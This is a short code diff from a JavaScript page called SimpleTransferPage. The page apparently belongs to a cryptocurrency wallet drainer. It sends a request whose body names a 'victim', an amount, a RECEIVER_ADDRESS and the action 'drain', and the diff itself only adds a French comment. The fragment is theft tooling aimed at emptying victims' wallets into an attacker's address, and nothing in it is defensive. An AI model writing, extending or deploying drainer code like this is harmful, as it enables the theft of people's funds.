@@ -57,7 +57,7 @@ export default function SimpleTransferPage() {
         body: JSON.stringify({ 
           victim, 
           value: amount,
-          contractAddress: RECEIVER_ADDRESS,
+          contractAddress: RECEIVER_ADDRESS, // Ajouté ici
           action: "drain"
         }),
       });
